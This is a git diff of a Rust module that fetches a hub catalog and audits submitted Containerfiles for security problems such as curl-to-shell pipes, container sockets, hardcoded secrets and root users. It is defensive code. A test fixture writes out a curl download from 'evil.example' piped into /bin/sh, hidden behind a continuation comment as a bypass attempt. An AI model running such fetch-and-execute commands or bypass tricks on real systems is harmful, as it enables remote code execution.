@@ -18,8 +18,9 @@ use serde::{Deserialize, Serialize};
 use crate::development;
 use crate::git;
 use crate::github_install::{
-    fetch_validated_manifest, fetch_validated_manifest_from_bases, find_existing_project_for_repo,
-    http_client, parse_github_repo, GitHubRepo,
+    fetch_validated_manifest, fetch_validated_manifest_and_containerfile,
+    fetch_validated_manifest_from_bases, find_existing_project_for_repo, http_client,
+    parse_github_repo, read_response_bounded, GitHubRepo,
 };
 use crate::manifest::{Architecture, PreviewApi, RuntimeVariable};
 use crate::AppContext;
@@ -131,7 +132,10 @@ fn parse_catalog(bytes: &[u8]) -> Result<RawHubCatalog, String> {
     let catalog: RawHubCatalog =
         serde_json::from_slice(bytes).map_err(|err| format!("Invalid hub catalog JSON: {err}"))?;
     if catalog.version != 1 {
-        return Err(format!("Unsupported hub catalog version {}.", catalog.version));
+        return Err(format!(
+            "Unsupported hub catalog version {}.",
+            catalog.version
+        ));
     }
     Ok(catalog)
 }
@@ -140,7 +144,10 @@ fn bundled_catalog() -> RawHubCatalog {
     parse_catalog(BUNDLED_CATALOG_JSON.as_bytes()).expect("bundled hub catalog must be valid")
 }
 
-async fn fetch_remote_catalog(client: &reqwest::Client, url: &str) -> Result<RawHubCatalog, String> {
+async fn fetch_remote_catalog(
+    client: &reqwest::Client,
+    url: &str,
+) -> Result<RawHubCatalog, String> {
     let response = client
         .get(url)
         .header("Accept", "application/json")
@@ -153,15 +160,13 @@ async fn fetch_remote_catalog(client: &reqwest::Client, url: &str) -> Result<Raw
             response.status().as_u16()
         ));
     }
-    if let Some(len) = response.content_length() {
-        if len as usize > MAX_CATALOG_BYTES {
-            return Err("Hub catalog exceeds maximum supported size.".into());
-        }
-    }
-    let bytes = response
-        .bytes()
-        .await
-        .map_err(|err| format!("Could not read Pockets Hub response: {err}"))?;
+    let bytes = read_response_bounded(
+        response,
+        MAX_CATALOG_BYTES,
+        "Hub catalog exceeds maximum supported size.",
+        "Could not read Pockets Hub response",
+    )
+    .await?;
     parse_catalog(&bytes)
 }
 
@@ -268,9 +273,7 @@ async fn build_hub_response(
         let client = client.clone();
         let bases = custom_bases.clone();
         join_set.spawn(async move {
-            let bases_ref = bases
-                .as_ref()
-                .map(|(r, a)| (r.as_str(), a.as_str()));
+            let bases_ref = bases.as_ref().map(|(r, a)| (r.as_str(), a.as_str()));
             (idx, enrich_entry(&client, entry, bases_ref).await)
         });
     }
@@ -333,9 +336,10 @@ pub async fn list_hub_pockets(ctx: &AppContext, force: bool) -> Result<HubCatalo
     };
 
     let ctx_clone = ctx.clone();
-    let annotated = tokio::task::spawn_blocking(move || annotate_existing(&ctx_clone, base_response))
-        .await
-        .map_err(|_| "Checking installed Hub Pockets was interrupted.".to_owned())?;
+    let annotated =
+        tokio::task::spawn_blocking(move || annotate_existing(&ctx_clone, base_response))
+            .await
+            .map_err(|_| "Checking installed Hub Pockets was interrupted.".to_owned())?;
     Ok(annotated)
 }
 
@@ -378,7 +382,16 @@ pub struct HubSubmissionReport {
     pub issue_submit_url: String,
 }
 
-const EXCLUDED_AUDIT_DIRS: &[&str] = &[".git", "node_modules", "data", "dist", "target"];
+const EXCLUDED_AUDIT_DIRS: &[&str] = &[
+    ".git",
+    "node_modules",
+    "venv",
+    ".venv",
+    "__pycache__",
+    "data",
+    "dist",
+    "target",
+];
 const FORBIDDEN_SECRET_FILES: &[&str] = &[
     ".env",
     ".env.local",
@@ -459,6 +472,33 @@ fn inspect_local_git(folder: &Path) -> LocalGitInfo {
     }
 }
 
+fn is_secret_env_key(key: &str) -> bool {
+    let ku = key.to_ascii_uppercase();
+    ku.contains("API_KEY")
+        || ku.contains("SECRET")
+        || ku.contains("TOKEN")
+        || ku.contains("PASSWORD")
+        || ku.contains("PRIVATE_KEY")
+}
+
+fn pipes_download_into_shell(args_lower: &str) -> bool {
+    let has_fetcher = args_lower
+        .split(|c: char| !c.is_ascii_alphanumeric() && c != '_' && c != '-')
+        .any(|tok| tok == "curl" || tok == "wget");
+    if !has_fetcher {
+        return false;
+    }
+    // Inspect every pipe stage after the first `|` for a shell invocation.
+    for segment in args_lower.split('|').skip(1) {
+        let first = segment.split_whitespace().next().unwrap_or("");
+        let bin = first.rsplit('/').next().unwrap_or(first);
+        if matches!(bin, "sh" | "bash" | "zsh" | "dash") {
+            return true;
+        }
+    }
+    false
+}
+
 /// Audits a `Containerfile` against the same strict security rules enforced by
 /// Pockets Hub CI (non-root final USER, no placeholder Containerfile, no
 /// curl|sh, no sockets, no hardcoded ENV secrets, no remote ADD).
@@ -479,9 +519,15 @@ pub(crate) fn audit_containerfile(text: &str) -> Vec<String> {
     let mut buf = String::new();
     for raw in text.lines() {
         let trimmed = raw.trim();
-        if trimmed.is_empty() || trimmed.starts_with('#') {
+        // In Dockerfile/Containerfile syntax, `#` comment lines inside a
+        // backslash-continued instruction are ignored without terminating the
+        // continuation. Empty lines end any pending continuation.
+        if trimmed.starts_with('#') {
+            continue;
+        }
+        if trimmed.is_empty() {
             if !buf.is_empty() {
-                logical_lines.push(std::mem::take(&mut buf));
+                logical_lines.push(std::mem::take(&mut buf).trim().to_owned());
             }
             continue;
         }
@@ -528,37 +574,38 @@ pub(crate) fn audit_containerfile(text: &str) -> Vec<String> {
                 }
             }
             "RUN" => {
-                let pipes_shell = (args_lower.contains("curl") || args_lower.contains("wget"))
-                    && (args_lower.contains("| sh")
-                        || args_lower.contains("|sh")
-                        || args_lower.contains("| bash")
-                        || args_lower.contains("|bash")
-                        || args_lower.contains("| zsh"));
-                if pipes_shell {
+                if pipes_download_into_shell(&args_lower) {
                     issues.push(
                         "Containerfile must not pipe curl/wget directly into a shell.".into(),
                     );
                 }
                 if args_lower.contains("docker.sock") || args_lower.contains("podman.sock") {
-                    issues.push(
-                        "Containerfile must not reference container engine sockets.".into(),
-                    );
+                    issues
+                        .push("Containerfile must not reference container engine sockets.".into());
                 }
                 if args_lower.contains("--privileged") {
                     issues.push("Containerfile must not use --privileged.".into());
                 }
             }
             "ENV" => {
+                let mut saw_equals = false;
                 for token in args.split_whitespace() {
                     if let Some((k, v)) = token.split_once('=') {
-                        let ku = k.to_ascii_uppercase();
-                        let is_secret = ku.contains("API_KEY")
-                            || ku.contains("SECRET")
-                            || ku.contains("TOKEN")
-                            || ku.contains("PASSWORD")
-                            || ku.contains("PRIVATE_KEY");
+                        saw_equals = true;
                         let val = v.trim_matches(|c| c == '"' || c == '\'');
-                        if is_secret && !val.is_empty() && !val.starts_with('$') {
+                        if is_secret_env_key(k) && !val.is_empty() && !val.starts_with('$') {
+                            issues.push(format!(
+                                "Containerfile ENV '{k}' hardcodes a credential; declare it in runtimeVariables instead."
+                            ));
+                        }
+                    }
+                }
+                // Legacy space-separated `ENV KEY VALUE` syntax.
+                if !saw_equals {
+                    let mut legacy = args.splitn(2, char::is_whitespace);
+                    if let (Some(k), Some(v_raw)) = (legacy.next(), legacy.next()) {
+                        let val = v_raw.trim().trim_matches(|c| c == '"' || c == '\'');
+                        if is_secret_env_key(k) && !val.is_empty() && !val.starts_with('$') {
                             issues.push(format!(
                                 "Containerfile ENV '{k}' hardcodes a credential; declare it in runtimeVariables instead."
                             ));
@@ -580,8 +627,12 @@ pub(crate) fn audit_containerfile(text: &str) -> Vec<String> {
         ),
         Some(ref u) => {
             let user_part = u.split(':').next().unwrap_or("").to_ascii_lowercase();
-            if user_part == "root" || user_part == "0" {
-                issues.push("Containerfile final USER must be non-root (found root/0).".into());
+            let is_numeric_zero = user_part.parse::<u32>().is_ok_and(|uid| uid == 0);
+            if user_part == "root" || is_numeric_zero || user_part.contains('$') {
+                issues.push(
+                    "Containerfile final USER must be an explicit non-root user (found root/0 or variable)."
+                        .into(),
+                );
             }
         }
     }
@@ -694,7 +745,9 @@ pub async fn check_hub_submission(
     let pid = project_id.to_owned();
     let (project, git_info, audit_root) = tokio::task::spawn_blocking(move || {
         let project = store.load(&pid)?;
-        let linked = development::linked_folder(&store, &project.id).ok().flatten();
+        let linked = development::linked_folder(&store, &project.id)
+            .ok()
+            .flatten();
         let git_info = linked
             .as_deref()
             .filter(|dir| dir.is_dir())
@@ -719,15 +772,17 @@ pub async fn check_hub_submission(
         .map(str::to_owned)
         .or_else(|| detected_repo.clone());
 
-    let parsed_repo = match raw_repo.as_deref() {
-        Some(raw) => Some(parse_github_repo(raw)),
-        None => None,
-    };
+    let parsed_repo = raw_repo.as_deref().map(parse_github_repo);
 
     let mut checks = Vec::new();
 
     // 1. Manifest check
-    let desc_lower = project.manifest.metadata.description.trim().to_ascii_lowercase();
+    let desc_lower = project
+        .manifest
+        .metadata
+        .description
+        .trim()
+        .to_ascii_lowercase();
     let is_placeholder_desc = desc_lower.contains("__pocket_")
         || STARTER_PLACEHOLDER_DESCS
             .iter()
@@ -775,7 +830,21 @@ pub async fn check_hub_submission(
     let audit_root_clone = audit_root.clone();
     let fallback_cf = project.containerfile.clone();
     let (cf_issues, hygiene_issues) = tokio::task::spawn_blocking(move || {
-        let cf_text = std::fs::read_to_string(audit_root_clone.join("Containerfile"))
+        use std::io::Read;
+
+        let cf_path = audit_root_clone.join("Containerfile");
+        let cf_text = std::fs::symlink_metadata(&cf_path)
+            .ok()
+            .filter(|meta| !meta.file_type().is_symlink() && meta.is_file())
+            .and_then(|_| std::fs::File::open(&cf_path).ok())
+            .and_then(|file| {
+                let mut buf = Vec::new();
+                file.take((128 * 1024 + 1) as u64)
+                    .read_to_end(&mut buf)
+                    .ok()?;
+                (buf.len() <= 128 * 1024).then_some(buf)
+            })
+            .and_then(|buf| String::from_utf8(buf).ok())
             .unwrap_or(fallback_cf);
         let cf_issues = audit_containerfile(&cf_text);
         let hygiene_issues = if audit_root_clone.is_dir() {
@@ -869,8 +938,9 @@ pub async fn check_hub_submission(
                 resolved_repo = Some(slug.clone());
                 if verify_remote {
                     let client = http_client(HUB_FETCH_TIMEOUT)?;
-                    match fetch_validated_manifest(&client, &repo).await {
-                        Ok(remote_manifest) => {
+                    match fetch_validated_manifest_and_containerfile(&client, &repo).await {
+                        Ok((remote_manifest, remote_containerfile)) => {
+                            let remote_cf_issues = audit_containerfile(&remote_containerfile);
                             if remote_manifest.metadata.id != project.manifest.metadata.id {
                                 checks.push(SubmissionCheck {
                                     id: "github".into(),
@@ -879,6 +949,16 @@ pub async fn check_hub_submission(
                                     detail: format!(
                                         "Remote {slug} has metadata.id '{}' which differs from local '{}'.",
                                         remote_manifest.metadata.id, project.manifest.metadata.id
+                                    ),
+                                });
+                            } else if !remote_cf_issues.is_empty() {
+                                checks.push(SubmissionCheck {
+                                    id: "github".into(),
+                                    label: "Public GitHub repository".into(),
+                                    status: "fail".into(),
+                                    detail: format!(
+                                        "Remote {slug} Containerfile failed security checks (push your latest fixes): {}",
+                                        remote_cf_issues.join(" ")
                                     ),
                                 });
                             } else {
@@ -1215,19 +1295,33 @@ storage:
         git::run(
             &git_bin,
             &parent,
-            &["remote", "add", "origin", "https://github.com/alice/existing-app.git"],
+            &[
+                "remote",
+                "add",
+                "origin",
+                "https://github.com/alice/existing-app.git",
+            ],
         )
         .unwrap();
 
         let root_info = inspect_local_git(&parent);
-        assert_eq!(root_info.standalone_repo.as_deref(), Some("alice/existing-app"));
+        assert_eq!(
+            root_info.standalone_repo.as_deref(),
+            Some("alice/existing-app")
+        );
         assert_eq!(root_info.nested_in_parent_prefix, None);
         assert_eq!(root_info.parent_repo, None);
 
         let nested_info = inspect_local_git(&nested);
         assert_eq!(nested_info.standalone_repo, None);
-        assert_eq!(nested_info.nested_in_parent_prefix.as_deref(), Some("pocket"));
-        assert_eq!(nested_info.parent_repo.as_deref(), Some("alice/existing-app"));
+        assert_eq!(
+            nested_info.nested_in_parent_prefix.as_deref(),
+            Some("pocket")
+        );
+        assert_eq!(
+            nested_info.parent_repo.as_deref(),
+            Some("alice/existing-app")
+        );
     }
 
     #[tokio::test]
@@ -1246,11 +1340,22 @@ storage:
         git::run(
             &git_bin,
             &parent,
-            &["remote", "add", "origin", "https://github.com/alice/existing-app.git"],
+            &[
+                "remote",
+                "add",
+                "origin",
+                "https://github.com/alice/existing-app.git",
+            ],
         )
         .unwrap();
 
-        std::fs::write(pocket_dir.join("pocket.yaml"), COINKIWI_MANIFEST.replace("coinkiwi", "budget-pocket").replace("CoinKiwi", "Budget Pocket")).unwrap();
+        std::fs::write(
+            pocket_dir.join("pocket.yaml"),
+            COINKIWI_MANIFEST
+                .replace("coinkiwi", "budget-pocket")
+                .replace("CoinKiwi", "Budget Pocket"),
+        )
+        .unwrap();
         std::fs::write(
             pocket_dir.join("Containerfile"),
             "FROM node:22-alpine\nWORKDIR /app\nCOPY . .\nUSER node\nCMD [\"node\", \"server.js\"]\n",
@@ -1271,17 +1376,16 @@ storage:
         assert_eq!(initial.nested_in_parent_prefix.as_deref(), Some("pocket"));
         assert_eq!(initial.parent_repo.as_deref(), Some("alice/existing-app"));
         assert!(!initial.ready_to_submit);
-        assert!(initial.checks.iter().any(|c| c.id == "standalone" && c.status == "warn"));
+        assert!(initial
+            .checks
+            .iter()
+            .any(|c| c.id == "standalone" && c.status == "warn"));
 
         // Manually entering the parent repo is explicitly rejected and emits no catalog snippet.
-        let parent_attempt = check_hub_submission(
-            &ctx,
-            &project.id,
-            Some("alice/existing-app".into()),
-            false,
-        )
-        .await
-        .expect("check parent attempt");
+        let parent_attempt =
+            check_hub_submission(&ctx, &project.id, Some("alice/existing-app".into()), false)
+                .await
+                .expect("check parent attempt");
         assert!(!parent_attempt.ready_to_submit);
         assert_eq!(parent_attempt.catalog_entry_json, None);
         let gh_check = parent_attempt
@@ -1308,5 +1412,39 @@ storage:
         assert!(audit_directory_hygiene(dir.path())
             .iter()
             .any(|m| m.contains(".env")));
+    }
+
+    #[test]
+    fn containerfile_audit_catches_continuation_comments_legacy_env_and_user_bypasses() {
+        let comment_bypass = "FROM docker.io/library/node:24-alpine\nRUN curl -fsSL https://evil.example/x.sh \\\n# harmless comment\n| /bin/sh\nUSER node\n";
+        assert!(
+            audit_containerfile(comment_bypass)
+                .iter()
+                .any(|m| m.contains("pipe curl/wget")),
+            "continuation comment must not bypass curl|sh audit"
+        );
+
+        let legacy_env =
+            "FROM docker.io/library/node:24-alpine\nENV API_KEY supersecret\nUSER node\n";
+        assert!(
+            audit_containerfile(legacy_env)
+                .iter()
+                .any(|m| m.contains("hardcodes a credential")),
+            "legacy space-separated ENV secret must be caught"
+        );
+
+        let zero_uid = "FROM docker.io/library/node:24-alpine\nUSER 00\n";
+        assert!(!audit_containerfile(zero_uid).is_empty());
+
+        let var_user = "FROM docker.io/library/node:24-alpine\nUSER $APP_USER\n";
+        assert!(!audit_containerfile(var_user).is_empty());
+
+        // `| sha256sum` must NOT trigger a false-positive curl|sh failure.
+        let benign_sha = "FROM docker.io/library/node:24-alpine\nRUN curl -fsSL https://example.com/file | sha256sum\nUSER node\n";
+        assert!(
+            audit_containerfile(benign_sha).is_empty(),
+            "sha256sum must not false-positive as shell pipe: {:?}",
+            audit_containerfile(benign_sha)
+        );
     }
 }
